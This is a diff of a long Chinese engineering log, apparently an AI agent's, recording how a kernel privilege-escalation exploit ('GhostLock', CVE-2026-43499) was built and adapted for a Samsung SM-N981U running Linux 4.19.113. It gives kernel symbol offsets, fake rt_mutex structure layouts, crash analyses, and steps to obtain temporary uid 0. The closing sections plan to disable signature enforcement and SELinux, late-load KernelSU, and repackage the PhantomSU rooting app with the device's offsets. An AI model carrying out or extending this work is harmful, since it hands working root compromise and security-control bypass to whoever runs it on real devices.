@@ -80,8 +80,8 @@
 | A21 | **guest 里 MCAST 通道默认不可用**（`setsockopt(IPPROTO_IP, MCAST_JOIN_SOURCE_GROUP, buf, 0x108)` → -1/EADDRNOTAVAIL，lo 未开组播）。因此 guest 里"栈中找不到涂写特征"是**必然结果**，不能据此推断 SOFF 错或 stamp-loss | §二一一二 | 在 guest 里判断涂写落点前，必须先确认该 setsockopt 返回 0 |
 | A22 | 判据顺序修正：先在 guest 里让 MCAST 返回 0（开 IFF_MULTICAST / 换源地址 / dummy 网卡），再谈落点校准 | §二一一二 | 不要在通道未通时做落点实验 |
 | A21（更正） | 264 字节 MCAST 通道**是通的**：`sizeof(group_source_req)=264`，`copy_from_user` 在 family 检查之前 ⇒ 拷贝必然落地。`errno=99` 是后续失败，不影响拷贝。**注意 ss_family 在 0x00 与 0x80**（不是 0x00/0x10） | §二一一三 | 不要再说"guest 通道不可用 / 涂写未发生" |
-| A23 | **186 的 /tmp 是 tmpfs，重启即清空** —— 曾因此丢失整套 QEMU 环境（源码/两个 Image/两份 vmlinux/全部 initramfs）。工作目录必须放 **/root/glqemu**（磁盘，854G 可用），并用 `ln -sfn /root/glqemu /tmp/glqemu` 兼容旧脚本 | §二一一八 | 不要在 /tmp 放任何需要留存的东西 |
-| A24 | 关键脚本/源码必须在本项目内留一份备份：`tmp/root/qemukit_rebuild/`（gl12_c1q.c、target_c1q.h、init_gl2.c、mc1-3.c、minpi2.c、gdb 脚本） | §二一一八 | 不要在 186 上只留唯一副本 |
+| A23 | **构建机 的 /tmp 是 tmpfs，重启即清空** —— 曾因此丢失整套 QEMU 环境（源码/两个 Image/两份 vmlinux/全部 initramfs）。工作目录必须放 **/root/glqemu**（磁盘，854G 可用），并用 `ln -sfn /root/glqemu /tmp/glqemu` 兼容旧脚本 | §二一一八 | 不要在 /tmp 放任何需要留存的东西 |
+| A24 | 关键脚本/源码必须在本项目内留一份备份：`tmp/root/qemukit_rebuild/`（gl12_c1q.c、target_c1q.h、init_gl2.c、mc1-3.c、minpi2.c、gdb 脚本） | §二一一八 | 不要在 构建机 上只留唯一副本 |
 
 ---
 
@@ -404,7 +404,7 @@ A116. **工程纪律（本会话踩坑汇总）**
       · push 后必须核对 md5（曾同大小不同内容；push 偶发 `error: closed`）
       · 崩溃后必须核对 KP 时间戳/PID 与跑前 uptime（多次抓到旧 KP）
       · **跑 + 读必须写在同一条 adb shell 命令里**（设备 3-10 秒内崩溃）
-      · 每条命令显式 `-s 192.168.31.142:5555`；
+      · 每条命令显式 `-s <device>:5555`；
         `adb devices` 里有 127.0.0.1:5555 / 127.0.0.1:6666 / emulator-5554 三个**非目标**设备，绝不触碰
 
 ## A117–A124（本会话 2353–2641 轮新增，全部有原始输出支撑）
@@ -3278,7 +3278,7 @@ KP1635 的那次 boot：oLoop.txt 实测 "kaslr slide=0x0 text=0xffffff800808000
 
 ### 设备状态（原始输出）
 ```
-adb connect 192.168.31.142:5555 → "No route to host"（连续 20 次，~5 分钟）
+adb connect <device>:5555 → "No route to host"（连续 20 次，~5 分钟）
 adb devices → 127.0.0.1:5555 / 127.0.0.1:6666 / emulator-5554（均非目标，按约束不动）
 ⇒ 目标机需现场重启；本轮后续改做离线设计
 ```
@@ -3393,7 +3393,7 @@ kernel.bin 在 syms 给出的 init_task(0xffffff800ac2f980) 处：
 
 ### 设备
 ```
-adb connect 192.168.31.142:5555 → No route to host（本轮多次）⇒ 仍需现场重启
+adb connect <device>:5555 → No route to host（本轮多次）⇒ 仍需现场重启
 ```
 
 ### ★ QEMU guest 内核与设备内核**偏移不同**（重要）
@@ -3540,8 +3540,8 @@ Step2  G12_CLEAN1=1 G12_R1_PC_REL=0x2c4d990 G12_R1_RIGHT_REL=0x2ba5dc8 ⇒ 期�
 
 ### 设备确认离线（不是 IP 变了）
 ```
-全网段扫 5555：只有 192.168.31.212（本机）与 192.168.31.135（禁止触碰）开放
-ip neigh: 192.168.31.142 → INCOMPLETE（不在线）
+全网段扫 5555：只有 <host>（本机）与 192.168.31.135（禁止触碰）开放
+ip neigh: <device> → INCOMPLETE（不在线）
 ⇒ 必须现场断电重启
 ```
 
@@ -3855,7 +3855,7 @@ KP1658: x0 = 0x0000002000000020（= 两个 0x20 ⇒ 内核局部量 nsops=32 之
 ## A267（round 1063 末）：32 位（compat）路线的前置条件核查
 ```
 设备：/system/lib（32 位库）+ /system/bin/linker 存在 ⇒ **CONFIG_COMPAT 开启** ✓
-186：有 clang-14（可 -target armv7a 出目标文件）但 **没有 arm32 链接器**（ld 只支持 x86/aarch64）
+构建机：有 clang-14（可 -target armv7a 出目标文件）但 **没有 arm32 链接器**（ld 只支持 x86/aarch64）
 ⇒ 要出 arm32 可执行文件，需要：① 装 binutils-arm-linux-gnueabihf，或 ② 手工拼 ELF32（几条 svc 指令 + 头）
 ```
 
@@ -3870,7 +3870,7 @@ KP1658: x0 = 0x0000002000000020（= 两个 0x20 ⇒ 内核局部量 nsops=32 之
 
 ## A268–A270（round 1064）：★★ 32 位（compat）路线打通 + compat 结构布局差异
 
-### A268 工具链打通（186）
+### A268 工具链打通（构建机）
 ```
 clang-14 + ld.lld 可出 armv7a 静态 ELF ✓（`--target=armv7a-linux-gnueabihf -nostdlib -static -fuse-ld=lld`）
 另装了 binutils-arm-linux-gnueabihf（arm-linux-gnueabihf-ld 可用）
@@ -4127,7 +4127,7 @@ target = g_text + 0x2c068e8 = 0xffffff800ac868e8
 ```
 KP1668: ------------[ cut here ]------------
         kernel BUG at kernel/locking/rtmutex_common.h:60!     ← rt_mutex_top_waiter() 里的
-        BUG_ON(w->lock != lock)                                 （源码 186: rtmutex_common.h:52-63）
+        BUG_ON(w->lock != lock)                                 （源码 构建机: rtmutex_common.h:52-63）
         pc : rt_mutex_adjust_prio_chain+0x838   lr : +0x2d4
 ⇒ 说明：① 目标页这次是映射的（否则又是 translation fault）
         ② erase 走完、链继续走 ⇒ 我们的假锁/waiter 被当作**合法结构**继续使用
@@ -4356,7 +4356,7 @@ G12_FX1_OWNER_REL=0x2baf980 跑出：kernel BUG at rtmutex_common.h:60
 
 ### A310 [6] `if (lock == orig_lock || rt_mutex_owner(lock) == top_task)` 是无条件的
 ```
-kernel/locking/rtmutex.c:600（186 源码树）：
+kernel/locking/rtmutex.c:600（构建机 源码树）：
   if (lock == orig_lock || rt_mutex_owner(lock) == top_task) { ... ret = -EDEADLK; goto out_unlock_pi; }
 rt_mutex_adjust_pi()（same tree, line 1126）：
   next_lock = waiter->lock;  rt_mutex_adjust_prio_chain(task, MIN, NULL, next_lock, NULL, task);
@@ -4903,7 +4903,7 @@ ffffff800816745c 段的指令：
 ⇒ 出现"不崩"的一次，但证据不足；且之后设备直接掉线
 ```
 
-### A365 ★ 设备 192.168.31.142 **完全不可达**
+### A365 ★ 设备 <device> **完全不可达**
 ```
 ping -c 2：2 packets transmitted, 0 received, 100% packet loss
 adb connect：No route to host
@@ -4939,7 +4939,7 @@ tree: parent=bits+0xbc(RED) / child=0 / left=0 ⇒ case 1 且 rebalance=NULL ⇒
 
 ### A368 设备仍不可达
 ```
-adb connect 192.168.31.142:5555 → No route to host（ping 亦 100% 丢包）
+adb connect <device>:5555 → No route to host（ping 亦 100% 丢包）
 ⇒ 本轮只做离线实装，未跑设备；设备恢复后直接 `bash tmp/root/try_two.sh`
 ```
 
@@ -5862,7 +5862,7 @@ buf = 栈基+0x3c60
       [3] CRASH no-rq1 no-getuid     marks: （空）      [KP] none
 ⇒ marks 空是因为**读取时设备正在重启**（adb offline），不是程序没写
 ⇒ KP 也读不到（同样时机问题）
-12:08 复检：ping 无响应、adb 无设备、`ip neigh` 显示 192.168.31.142 **FAILED**（不在网络）
+12:08 复检：ping 无响应、adb 无设备、`ip neigh` 显示 <device> **FAILED**（不在网络）
 ⇒ 结论：这 3 次的 marks/KP 都还没拿到；需要设备稳定在线后读 /sdcard/gl_marks.txt（持久）
    下次恢复后**只跑 1 次**（N=1），跑完立刻（不等待）读 marks，再决定是否继续
 ```
@@ -6235,7 +6235,7 @@ stage3（CLEAN_PS + PS_L0=1 + PS_MARK）→ 仍崩；KP1889：
 
 ## A471（round 1147）★★★ 推翻：MCAST_MSFILTER 用 memdup_user ⇒ 拷到堆，从不写内核栈
 ```
-内核源码树存在：186:/root/glqemu/linux-4.19.113（Makefile VERSION=4 PATCHLEVEL=19 SUBLEVEL=113 ✓ 同版本）
+内核源码树存在：构建机:/root/glqemu/linux-4.19.113（Makefile VERSION=4 PATCHLEVEL=19 SUBLEVEL=113 ✓ 同版本）
 net/ipv4/ip_sockglue.c  case MCAST_MSFILTER（setsockopt 分支）：
     gsf = memdup_user(optval, optlen);        ← kmalloc + copy_from_user ⇒ **堆**
     ...
@@ -6312,7 +6312,7 @@ pselect 源码（fs/select.c 4.19.113 实证）：
 
 ## A475（round 1149–1151）★★ QEMU 无法作为 CLEAN_PS 的验证平台（缺 perf 栈泄漏）
 ```
-改造过程（都在 186 上做）：
+改造过程（都在 构建机 上做）：
   1) initrd 里的 gl12g 是 12-29 旧版（strings 无 G12_CLEAN_PS / G12_PS_NFDS）⇒ 换入 p26
   2) 旧启动器 t80/init_mid2.c 设 G12_SKIP_LEAK=1 + 硬编码地址的 mid2 拓扑 ⇒ 从不真泄漏
      新写 t80/init_ps.c：G12_TEXT_BASE(kallsyms) / G12_TASK_ABS=init_task / G12_SKIP_SLIDE=1
@@ -6495,7 +6495,7 @@ p33 = 022af4137fbbb620556c9721bd49958e（CLEAN_PS 里 g_task 优先取 g_cur）
    p26：pc=_raw_spin_trylock+0x1c、lr=+0x2d4  → trylock 内部 NULL 解引用（lock 无效）
    p33：pc=+0x838(BUG 桩)、lr=+0x2d4          → **+0x2d4 处就是 BUG_ON 本身**，不是 trylock
 ⇒ 说明 lock 已经是有效的 mirror（过了 trylock），现在卡在 +0x2d4 这条断言上
-⇒ 下一步（A489）：用 186 上的内核源码定位 rt_mutex_adjust_prio_chain 里 +0x2d4 对应哪条 BUG_ON
+⇒ 下一步（A489）：用 构建机 上的内核源码定位 rt_mutex_adjust_prio_chain 里 +0x2d4 对应哪条 BUG_ON
    （候选：rt_mutex_top_waiter 的 BUG_ON(w->lock != lock)，即 rtmutex_common.h:60）
    然后把该断言的两个操作数（w->lock 与 lock）在设备侧想办法分开验证
 
@@ -6503,7 +6503,7 @@ p33 = 022af4137fbbb620556c9721bd49958e（CLEAN_PS 里 g_task 优先取 g_cur）
 ```
 配置实测：
   设备 /proc/config.gz：CONFIG_RT_MUTEXES=y，# CONFIG_DEBUG_RT_MUTEXES is not set
-  186 .config        ：# CONFIG_DEBUG_RT_MUTEXES is not set
+  构建机 .config        ：# CONFIG_DEBUG_RT_MUTEXES is not set
 ⇒ struct rt_mutex_waiter = tree_entry@0x00(24B) / pi_tree_entry@0x18 / task@0x30 / lock@0x38 / prio@0x40 / deadline@0x48
   与 CLEAN_PS 的写入偏移（fs+0x08→tree.pc, +0x38→task, +0x40→lock, +0x48→prio, +0x50→deadline,
   +0x58→mirror.wait_lock, +0x60→rb_root, +0x68→leftmost, +0x70→owner）**逐项吻合**
@@ -7549,7 +7549,7 @@ ENVS 变更：G12_W_TIMEOUT_MS=3000 → **30000**；G12_PS_LK_INITPI 移除 → 
    fs+0x40 → waiter+0x38 = waiter->lock = lk 值
 ★ 本轮把 ENVS 改成 G12_BUF_OFF=0x3cd8 + G12_PS_LK_REL=0x0（lk=bits+0x00，
    首字 fs+0x00=0 ⇒ trylock 成功；leftmost=*(bits+0x18)=fs+0x18=0 ⇒ 走 +0x314）
-★ 设备状态：192.168.31.142 自 17:53 起**整机失联**（ping 100% loss、5555 No route to host），
+★ 设备状态：<device> 自 17:53 起**整机失联**（ping 100% loss、5555 No route to host），
    属硬 hang，需物理重启后才能验证该配置。
 
 ## A534（round 1197）★★ QEMU 实测 stack_fds 偏移 = base+0x3cc8，与设备 30/30 的 0x3ce0 交叉验证
@@ -7612,7 +7612,7 @@ p55 = ac776ae267474ef4e60ff4095beba03f
 ⇒ 结论：**设备二进制无法在 QEMU 里端到端跑通**（除非把这一步也移植/旁路）。
    QEMU 侧目前只能用于"单点测量"（如 A534 的 stack_fds 偏移，用自写最小 guest），
    不能用来验证整条链。
-⇒ 因此判据 A 的设备侧验证只能等 192.168.31.142 物理重启后跑 a535-device。
+⇒ 因此判据 A 的设备侧验证只能等 <device> 物理重启后跑 a535-device。
 （附带：这也说明 exploit 的 early stage 与设备内核强耦合，QEMU 复现价值有限。）
 
 ## ★★★ A538（round 1199）判据 A 在设备上达成：rb_erase_cached 真正执行
@@ -8583,7 +8583,7 @@ p93 重跑（同 md5 a30caf5f、同 ENVS）：
 ## A581（round 1226）QEMU 断点未命中；但设备几何被 KP 栈范围确认是**固定**的
 ```
 【1】QEMU（AGENTS R3）
-  ssh 186 跑 /root/glqemu/wdrun.sh（-S + gdb-multiarch + wdepth.py，断 rt_mutex_adjust_prio_chain）
+  ssh 构建机 跑 /root/glqemu/wdrun.sh（-S + gdb-multiarch + wdepth.py，断 rt_mutex_adjust_prio_chain）
   原始输出：
      offsets tasks=0x348 stack=0x20 pi_blocked_on=0x6e8
      （150s 内断点从未命中，wd.out 无任何 CHAIN/BLK 行）
@@ -9056,7 +9056,7 @@ p93 重跑（同 md5 a30caf5f、同 ENVS）：
      **前后都是 0**，不能证明 cred 被改写。
    ⇒ 在 QEMU 里验证写入必须用 gdb 读 task_struct 内存比对，不能用 uid。
 
-【3】新建的 QEMU 试验台（可复用，都在 186:/root/glqemu/）
+【3】新建的 QEMU 试验台（可复用，都在 构建机:/root/glqemu/）
    · init_env.c → init_env：从 /proc/cmdline 解析所有 G12_* 并 setenv，再 exec /glf
      ⇒ 以后跑实验只改 qemu -append，不必重编 launcher。
    · qrun_env.sh "<append 参数>" [秒]：打包 init_env+glf.p115 直接跑，打印 guest 关键行。
@@ -11296,7 +11296,7 @@ echo "=== KP 尾 4 ==="; grep -a "^KP " tmp/root/credhack_attempts.log|tail -4|s
 ```
 【来源】https://github.com/ccp-p/ghostlock-cve-2026-43499-4.19-k40 （Apache-2.0，改编自 NebuSec/CyberMeowfia IonStack）
   含完整源码：src/{main,util,slide,fops,pipe,root,preload}.c + kernelsnitch/ + 逐设备 target.h + Makefile
-【网络环境】宿主 HTTPS 走代理 192.168.31.12:2323，对 github/pypi 握手失败(000)；**curl --noproxy '*' 可直连(200)**
+【网络环境】宿主 HTTPS 走代理 <proxy>:2323，对 github/pypi 握手失败(000)；**curl --noproxy '*' 可直连(200)**
   ⇒ 以后下载一律加 --noproxy '*'。git clone 也可用 GIT_SSL_NO_VERIFY 或直连。
 【本机偏移解析】用 tmp/root/kernel_extract/syms.txt 解析 target.h 所需 21 个符号，**21/21 全部命中**：
   ashmem_misc 0xffffff800ad65610 (fops 槽 +0x10)、ashmem_fops 0xffffff8009b6c1c0、
@@ -11776,7 +11776,7 @@ echo "=== KP 尾 4 ==="; grep -a "^KP " tmp/root/credhack_attempts.log|tail -4|s
 
 ## A721（round 1400+ / 2026-01-01）★★★★★ 新 boot 复跑：stage-a/stage-b 均 ret=0；catcher 走进 preflight；发现 0x10 偏移错源
 
-【本轮设备：192.168.31.142:5555，SM-N981U，4.19.113-27095354】
+【本轮设备：<device>:5555，SM-N981U，4.19.113-27095354】
 
 一、boot#1（01:44 起，slide=0x150000）
   1) 修 parent 后跑 hyb32（parent=ashmem_misc.fops-8=0xffffff800aeb5618，fake_lock）：
@@ -12543,3 +12543,92 @@ echo "=== KP 尾 4 ==="; grep -a "^KP " tmp/root/credhack_attempts.log|tail -4|s
 - 写了包装脚本 /data/local/tmp/gl/a55su：自动从 ps 找 uid0 的 sh（service pid），套 env 调 client -c；
   实测 `a55su id` 同样 uid=0。
 - 注：临时 root，重启即失效；重启后先跑 /tmp/a59_loop.sh 重新拿服务，再用 a55su。
+
+### A769（goal-42fa383b round 1）KSU 路线起手：KernelSU clone + 支持情况
+- 设备内核条件：CONFIG_MODULES=y、MODVERSIONS=y、MODULE_SIG=y、MODULE_SIG_FORCE=y、
+  KDP_CRED/NS/DMAP=y、SECURITY_DEFEX=y；vermagic 候选 "4.19.113-27095354 … SMP PREEMPT … modversions aarch64"。
+- /sys/module/module/parameters/sig_enforce 存在，但 shell 域（即使 uid=0）读/写均 Permission denied（SELinux）。
+- clone tiann/KernelSU → tmp/root/ksu/KernelSU；docs/README.md:23 说 4.14+ 可但需手动编进内核（non-GKI）。
+  官方主干代码面向 5.x+（大量 LINUX_VERSION_CODE>=5.x 分支）。
+- 找到 4.19 可用 fork：makeye/KernelSU-Next-4.19、lyu323/KernelSU-A32-4.19-port、
+  Rissu fork（4.4~6.18+，有 LKM release）。
+- 下一步：查这些 fork 的 LKM/内建形态；找 Samsung SM-N981U 4.19.113 内核源码（opensource.samsung.com）；
+  exploit 写 sig_enforce（0xffffff800ac4c9c0+slide）=0。
+
+### A770（goal-42fa383b round 2）4.19 KernelSU 路线调研
+- KernelSU-Next-4.19 (makeye) 是 AnyKernel3 内建编译 action（编进内核镜像），锁 BL 不能用。
+- 可用参考（4.19 late-load）：
+  · github-oriented-programmer/ghostlock-cve-2026-43499-zte_a2322_4.19：4.19 上 "临时 root →
+    disable module signature enforcement → late-loads KernelSU"。
+  · xyxdaily/pixel-ksu-root-cve：GhostLock 给 "root credentials + su daemon 把 CAP_SU 交给
+    已装好的 KernelSU Manager"。
+  · CKwasd/zenfone9-ghostlock：KernelSU LKM late-load（GKI 5.10 例）。
+- 下一步：看 ZTE_A2322 4.19 仓库的做法细节（怎么关签名、KSU 模块怎么来）；以及 Samsung N981U
+  4.19.113 源码（vermagic / Module.symvers）。
+
+### A771（goal-42fa383b round 4-7）pixel-ksu-root-cve 路线要点（su daemon + KernelSU late-load）
+- clone 到 tmp/root/ksu/pixel-ksu-root-cve。关键文件（cves/cve-2026-43499-ghostlock/）：
+  root.c、preload.c、main.c、su_daemon.c、61/、common.h、fops.c、offset.h。
+- 流程（README + root.c + su_daemon.c）：
+  · 拿到 uid0 后 setgid(0)/setuid(0)，写 0 到 /sys/fs/selinux/enforce（关 SELinux），
+    install_embedded_su() → 把内嵌 su helper 拷到 tmpfs、打标签、以 `su --umh <uid>` 拉起 root daemon；
+  · su_daemon.c：Unix socket root daemon，按 peer uid 授权（RMG_CLIENT_UID/RMG_APP_UID），
+    给 root shell / 传 fd / **KernelSU LKM late-load**；
+  · verify_kernelsu_control()：`syscall(SYS_reboot, 0xDEADBEEF, 0xCAFEBABE, 0, &fd)` 拿 KernelSU 驱动 fd，
+    ioctl _IOR('K',2,ksu_get_info) 检查 version/flags；
+  · run_s25u_late_load()：unshare(CLONE_NEWNS) → bind mount S25U_KSUD_PATH 到 LOGCAT_PATH → ksud late-load。
+- 该仓库 flavors 只到 android15-6.6 / android14-6.1，无 4.19 target。
+- 对我们：① 我们是 u:r:shell:s0，写不了 /sys/fs/selinux/enforce；② 4.19 没有现成 KernelSU 模块。
+  要自己解决：exploit 写 sig_enforce=0 + 自建 4.19 KernelSU LKM（vermagic 4.19.113-27095354）。
+
+### A772（goal-42fa383b round 11-13）PhantomSU 适配评估：按 kernel release 匹配，但 G986U1 profile 偏移对不上 N981U
+- PhantomSU repo(104M) /tmp/PhantomSU 已 checkout 到 Ragnarok93 main d8b4ead (2026-12-30)。
+- 匹配方式：app/src/main/assets/kernel_profiles/<uname-r>.conf，精确按 uname -r 匹配
+  （我们 4.19.113-27095354 → 命中 4.19.113-27095354.conf）。
+- 但该 conf 的 offset 是 G986U1 内核的，与我们 N981U vmlinux 比对：
+  · init_task: conf 0x2baf9c0 vs 我们 0x2baf980（差 64）
+  · empty_zero_page: conf 0x245a000 vs 我们 0x2462000（差 0x8000）
+  · selinux_enforcing: conf 0x245d200 vs 我们 0x2465200
+  ⇒ 两份 4.19.113-27095354 内核镜像 offset 不同 → 需要为 N981U 生成新 profile。
+- payload：PhantomSU 嵌入 libghostlock_s20.so（g49，读 KS_* env）；我们现有 n98i 读 IONSTACK_* env。
+- 构建：gradle 9.7.1 已下载到 ~/.gradle/wrapper/dists（curl 走代理）；构建卡在 toolchain JDK21 需下载
+  （api.foojay.io）→ 需装 JDK21 或指定 org.gradle.java.installations / disable auto-download。
+- 前置：设备已装 Shizuku（moe.shizuku.privileged.api）；PhantomSU 未装；无 GitHub release，需自建 APK。
+
+### A773（goal-42fa383b round 17-18）PhantomSU APK 已在 构建机 编出并装机；开始做 N981U profile 偏移
+- 构建机 构建链：装 JDK21(Temurin ~/jdk21)、rustup + aarch64-linux-android target；
+  env: JAVA_HOME=~/jdk21 ANDROID_HOME=/opt/android-sdk GRADLE_OPTS="-Dhttp.proxyHost=<proxy> -Dhttp.proxyPort=2323 ..."
+  `./gradlew --no-daemon :app:assembleDebug` → BUILD SUCCESSFUL 2m21s。
+  APK: /root/PhantomSU/build/app/outputs/apk/debug/PhantomSU-v0.1(1)-arm64-v8a-debug.apk (26,252,248B)
+  → scp 到本机 /tmp/psu-debug.apk → adb install -r → Success。
+- N981U (本机 vmlinux.elf) 符号 offset（base=0xffffff8008080000）：
+  · init_task 0x2baf980（conf 是 0x2baf9c0）
+  · empty_zero_page 0x2462000（conf 0x245a000）
+  · selinux_enforcing 0x2465200（conf 0x245d200）
+  · security_hook_heads 0x244f7f8
+  · root_task_group 0x32e7c00
+  · loggers 0x2ba5dc8 → loggers[0][1] = 0x2ba5dd8 = 与 conf slide_loggers_0_1 相同（这项同）。
+- 下一步：把 4.19.113-27095354.conf 改成 N981U 值（其余 task_struct/cred 字段待核），改 moepr/PhantomSU fork，
+  构建机 重建 → 装 → Shizuku 授权跑。
+
+### A774（goal-42fa383b round 19-28）PhantomSU 上线进度
+- 构建机 上 JDK21(Temurin ~/jdk21) + rustup(aarch64-linux-android) + ANDROID_HOME=/opt/android-sdk 可构建；
+  fork moepr/PhantomSU：已改 4.19.113-27095354.conf 的 init_task/empty_zero_page/selinux_enforcing 为 N981U 值（commit e245601），
+  构建出 PhantomSU-v0.1(2)-arm64-v8a-debug.apk 并 adb install（包名 com.phantomsu.app，应用显示名 GhostLock）。
+- 设备 Shizuku 在跑；已用 uiautomator 打开 Shizuku 授权开关 (GhostLock com.phantomsu.app → checked=true)。
+- PhantomSU 主界面：根服务未运行 → 点重试 → 报
+  "srmd did not start: srmd --root-exec /data/local/tmp/gl/a55_root_client did not prove uid 0 (root client exit=2)"；
+  原因：a55_root_client 缺 env（IONSTACK_A55_ABSTRACT_NAME/NONCE/EXPECT_SERVICE_PID），需先跑 GhostLock 会话。
+- 从 构建机 的 fork 拉出 assets/gl（app_run_g49.sh, avc_client.sh, g49_wrapper.sh）和 jniLibs（libghostlock_s20.so 等）
+  到本机 /tmp/psu_gl 并推到设备 /data/local/tmp/gl（临时验证）。app_run_g49.sh 需 GL_ALLOW_ARM=1。
+- 用户指出：/data/local/tmp 是 tmpfs，脚本应嵌入 APK（assets/jniLibs），让 app 运行时自举。下一步把 N981U payload（n98i）
+  嵌进 fork 的 assets/gl/jniLibs + profile，重建 APK → 装 → app 自己跑 → srmd/su。
+
+### A775（goal-42fa383b round 29-33）PhantomSU 适配现状
+- 构建机 fork 的 jniLibs sha256：libghostlock_s20.so=7bea6a61…（= profile payload.sha256，配套）；
+  libextract.so=cd6f17c8…；libghostlock.so=6798b1b8…。
+- 设备 /data/local/tmp/gl 有：ionstack_n98i.so(27702cba…)、ionstack_preload.g49.so(b87aafca…)、
+  libghostlock_s20.so(0cf06fdb… md5)——三者不是同一文件。
+- profile task_struct 偏移与我们 N981U 的用法一致(pid=1600/0x640, cred=2040/0x7f8, comm=2048/0x800)。
+- 待办：把 n98i 之类 N981U payload 装进 jniLibs 并同步 profile sha；plpha 余下偏移对齐；
+  构建机 重建 APK → 装 → app 自举跑（不依赖 /data/local/tmp 手工文件）。
